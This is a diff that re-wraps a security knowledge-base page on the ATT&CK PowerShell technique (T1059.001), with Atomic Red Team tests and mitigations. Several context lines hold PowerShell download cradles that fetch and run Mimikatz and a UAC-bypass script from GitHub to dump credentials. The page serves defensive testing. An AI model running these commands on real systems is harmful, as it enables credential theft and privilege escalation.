@@ -52,13 +52,25 @@ severity_boost:
 
 ## High-Level Description
 
-Adversaries may abuse PowerShell commands and scripts for execution. PowerShell is a powerful interactive command-line interface and scripting environment included in the Windows operating system. Adversaries can use PowerShell to perform a number of actions, including discovery of information and execution of code. Examples include the <code>Start-Process</code> cmdlet which can be used to run an executable and the <code>Invoke-Command</code> cmdlet which runs a command locally or on a remote computer (though administrator permissions are required to use PowerShell to connect to remote systems).
+Adversaries may abuse PowerShell commands and scripts for execution. PowerShell
+is a powerful interactive command-line interface and scripting environment
+included in the Windows operating system. Adversaries can use PowerShell to
+perform a number of actions, including discovery of information and execution of
+code. Examples include the <code>Start-Process</code> cmdlet which can be used
+to run an executable and the <code>Invoke-Command</code> cmdlet which runs a
+command locally or on a remote computer (though administrator permissions are
+required to use PowerShell to connect to remote systems).
 
-PowerShell may also be used to download and run executables from the Internet, which can be executed from disk or in memory without touching disk.
+PowerShell may also be used to download and run executables from the Internet,
+which can be executed from disk or in memory without touching disk.
 
-A number of PowerShell-based offensive testing tools are available, including Empire, PowerSploit, PoshC2, and PSAttack.
+A number of PowerShell-based offensive testing tools are available, including
+Empire, PowerSploit, PoshC2, and PSAttack.
 
-PowerShell commands/scripts can also be executed without directly invoking the <code>powershell.exe</code> binary through interfaces to PowerShell's underlying <code>System.Management.Automation</code> assembly DLL exposed through the .NET framework and Windows Common Language Interface (CLI).
+PowerShell commands/scripts can also be executed without directly invoking the
+<code>powershell.exe</code> binary through interfaces to PowerShell's underlying
+<code>System.Management.Automation</code> assembly DLL exposed through the .NET
+framework and Windows Common Language Interface (CLI).
 
 ## Kill Chain Phase
 
@@ -77,11 +89,14 @@ PowerShell commands/scripts can also be executed without directly invoking the <
 
 ### Atomic Red Team Tests
 
-The following tests are from [Atomic Red Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable ways to test this technique:
+The following tests are from [Atomic Red
+Team](https://github.com/redcanaryco/atomic-red-team) and provide actionable
+ways to test this technique:
 
 ### Atomic Test 1: Mimikatz
 
-Download Mimikatz and dump credentials. Upon execution, mimikatz dump details and password hashes will be displayed.
+Download Mimikatz and dump credentials. Upon execution, mimikatz dump details
+and password hashes will be displayed.
 
 **Supported Platforms:** windows
 **Elevation Required:** Yes
@@ -92,9 +107,13 @@ powershell.exe "IEX (New-Object Net.WebClient).DownloadString('#{mimurl}'); Invo
 
 ### Atomic Test 2: Run BloodHound from local disk
 
-Upon execution SharpHound will be downloaded to disk, imported and executed. It will set up collection methods, run and then compress and store the data to the temp directory on the machine. If system is unable to contact a domain, proper execution will not occur.
+Upon execution SharpHound will be downloaded to disk, imported and executed. It
+will set up collection methods, run and then compress and store the data to the
+temp directory on the machine. If system is unable to contact a domain, proper
+execution will not occur.
 
-Successful execution will produce stdout message stating "SharpHound Enumeration Completed". Upon completion, final output will be a \*BloodHound.zip file.
+Successful execution will produce stdout message stating "SharpHound Enumeration
+Completed". Upon completion, final output will be a \*BloodHound.zip file.
 
 **Supported Platforms:** windows
 
@@ -107,13 +126,18 @@ Start-Sleep 5
 
 **Dependencies:**
 
-- SharpHound.ps1 must be located at "PathToAtomicsFolder\..\ExternalPayloads\SharpHound.ps1"
+- SharpHound.ps1 must be located at
+  "PathToAtomicsFolder\..\ExternalPayloads\SharpHound.ps1"
 
 ### Atomic Test 3: Run Bloodhound from Memory using Download Cradle
 
-Upon execution SharpHound will load into memory and execute against a domain. It will set up collection methods, run and then compress and store the data to the temp directory. If system is unable to contact a domain, proper execution will not occur.
+Upon execution SharpHound will load into memory and execute against a domain. It
+will set up collection methods, run and then compress and store the data to the
+temp directory. If system is unable to contact a domain, proper execution will
+not occur.
 
-Successful execution will produce stdout message stating "SharpHound Enumeration Completed". Upon completion, final output will be a \*BloodHound.zip file.
+Successful execution will produce stdout message stating "SharpHound Enumeration
+Completed". Upon completion, final output will be a \*BloodHound.zip file.
 
 **Supported Platforms:** windows
 
@@ -126,7 +150,9 @@ Start-Sleep 5
 
 ### Atomic Test 4: Mimikatz - Cradlecraft PsSendKeys
 
-Run mimikatz via PsSendKeys. Upon execution, automated actions will take place to open file explorer, open notepad and input code, then mimikatz dump info will be displayed.
+Run mimikatz via PsSendKeys. Upon execution, automated actions will take place
+to open file explorer, open notepad and input code, then mimikatz dump info will
+be displayed.
 
 **Supported Platforms:** windows
 **Elevation Required:** Yes
@@ -137,9 +163,11 @@ $url='https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b10
 
 ### Atomic Test 5: Invoke-AppPathBypass
 
-Note: Windows 10 only. Upon execution windows backup and restore window will be opened.
+Note: Windows 10 only. Upon execution windows backup and restore window will be
+opened.
 
-Bypass is based on: <https://enigma0x3.net/2017/03/14/bypassing-uac-using-app-paths/>
+Bypass is based on:
+<https://enigma0x3.net/2017/03/14/bypassing-uac-using-app-paths/>
 
 **Supported Platforms:** windows
 
@@ -151,19 +179,26 @@ Powershell.exe "IEX (New-Object Net.WebClient).DownloadString('https://raw.githu
 
 If Atomic Red Team tests are not applicable, manually verify the technique by:
 
-1. **Identify Attack Surface**: Determine if the target environment is susceptible to PowerShell by examining the target platforms (Windows).
+1. **Identify Attack Surface**: Determine if the target environment is
+   susceptible to PowerShell by examining the target platforms (Windows).
 
-2. **Assess Existing Defenses**: Review whether mitigations for T1059.001 are in place. If defenses are absent or misconfigured, this technique may be exploitable.
+2. **Assess Existing Defenses**: Review whether mitigations for T1059.001 are in
+   place. If defenses are absent or misconfigured, this technique may be
+   exploitable.
 
-3. **Execute Test**: Use tools and methods described in the MITRE ATT&CK page and external references below.
+3. **Execute Test**: Use tools and methods described in the MITRE ATT&CK page
+   and external references below.
 
 ## Remediation Guide
 
 ### M1042 Disable or Remove Feature or Program
 
-It may be possible to remove PowerShell from systems when not needed, but a review should be performed to assess the impact to an environment, since it could be in use for many legitimate purposes and administrative functions.
+It may be possible to remove PowerShell from systems when not needed, but a
+review should be performed to assess the impact to an environment, since it
+could be in use for many legitimate purposes and administrative functions.
 
-Disable/restrict the WinRM Service to help prevent uses of PowerShell for remote execution.
+Disable/restrict the WinRM Service to help prevent uses of PowerShell for remote
+execution.
 
 ### M1049 Antivirus/Antimalware
 
@@ -175,13 +210,20 @@ Set PowerShell execution policy to execute only signed scripts.
 
 ### M1026 Privileged Account Management
 
-When PowerShell is necessary, consider restricting PowerShell execution policy to administrators. Be aware that there are methods of bypassing the PowerShell execution policy, depending on environment configuration.
+When PowerShell is necessary, consider restricting PowerShell execution policy
+to administrators. Be aware that there are methods of bypassing the PowerShell
+execution policy, depending on environment configuration.
 
-PowerShell JEA (Just Enough Administration) may also be used to sandbox administration and limit what commands admins/users can execute through remote PowerShell sessions.
+PowerShell JEA (Just Enough Administration) may also be used to sandbox
+administration and limit what commands admins/users can execute through remote
+PowerShell sessions.
 
 ### M1038 Execution Prevention
 
-Use application control where appropriate. PowerShell Constrained Language mode can be used to restrict access to sensitive or otherwise dangerous language elements such as those used to execute arbitrary Windows APIs or files (e.g., `Add-Type`).
+Use application control where appropriate. PowerShell Constrained Language mode
+can be used to restrict access to sensitive or otherwise dangerous language
+elements such as those used to execute arbitrary Windows APIs or files (e.g.,
+`Add-Type`).
 
 ## Detection
 
@@ -201,13 +243,20 @@ Use application control where appropriate. PowerShell Constrained Language mode 
 
 ## References
 
-- [Microsoft PSfromCsharp APR 2014](https://blogs.msdn.microsoft.com/kebab/2014/04/28/executing-powershell-scripts-from-c/)
-- [SilentBreak Offensive PS Dec 2015](https://web.archive.org/web/20190508170150/https://silentbreaksecurity.com/powershell-jobs-without-powershell-exe/)
-- [FireEye PowerShell Logging 2016](https://www.fireeye.com/blog/threat-research/2016/02/greater_visibilityt.html)
+- [Microsoft PSfromCsharp APR
+  2014](https://blogs.msdn.microsoft.com/kebab/2014/04/28/executing-powershell-scripts-from-c/)
+- [SilentBreak Offensive PS Dec
+  2015](https://web.archive.org/web/20190508170150/https://silentbreaksecurity.com/powershell-jobs-without-powershell-exe/)
+- [FireEye PowerShell Logging
+  2016](https://www.fireeye.com/blog/threat-research/2016/02/greater_visibilityt.html)
 - [Github PSAttack](https://github.com/Exploit-install/PSAttack-1)
 - [inv_ps_attacks](https://powershellmagazine.com/2014/07/16/investigating-powershell-attacks/)
-- [Malware Archaeology PowerShell Cheat Sheet](http://www.malwarearchaeology.com/s/Windows-PowerShell-Logging-Cheat-Sheet-ver-June-2016-v2.pdf)
-- [TechNet PowerShell](https://technet.microsoft.com/en-us/scriptcenter/dd742419.aspx)
-- [Sixdub PowerPick Jan 2016](https://web.archive.org/web/20160327101330/http://www.sixdub.net/?p=367)
-- [Atomic Red Team - T1059.001](https://github.com/redcanaryco/atomic-red-team/tree/master/atomics/T1059.001)
+- [Malware Archaeology PowerShell Cheat
+  Sheet](http://www.malwarearchaeology.com/s/Windows-PowerShell-Logging-Cheat-Sheet-ver-June-2016-v2.pdf)
+- [TechNet
+  PowerShell](https://technet.microsoft.com/en-us/scriptcenter/dd742419.aspx)
+- [Sixdub PowerPick Jan
+  2016](https://web.archive.org/web/20160327101330/http://www.sixdub.net/?p=367)
+- [Atomic Red Team -
+  T1059.001](https://github.com/redcanaryco/atomic-red-team/tree/master/atomics/T1059.001)
 - [MITRE ATT&CK - T1059.001](https://attack.mitre.org/techniques/T1059/001)
